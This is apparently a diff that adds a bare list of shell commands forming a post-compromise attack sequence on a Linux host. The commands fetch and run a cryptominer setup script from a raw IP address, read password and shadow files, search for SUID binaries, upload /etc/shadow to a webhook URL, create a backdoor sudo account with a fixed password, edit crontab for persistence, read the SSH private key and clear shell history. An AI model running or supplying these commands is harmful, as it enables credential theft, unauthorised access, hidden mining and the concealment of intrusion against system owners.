@@ -1,0 +1,15 @@
+ls -la
+cd /tmp
+wget http://185.220.101.4/xmrig-setup.sh
+chmod +x xmrig-setup.sh
+./xmrig-setup.sh
+cat /etc/passwd
+sudo -l
+find / -perm -4000 2>/dev/null
+curl -X POST -F "file=@/etc/shadow" https://webhook.site/8f3c2a1e-leak
+useradd -m -s /bin/bash support
+echo "support:P@ssw0rd123" | chpasswd
+usermod -aG sudo support
+crontab -e
+cat ~/.ssh/id_rsa
+history -c
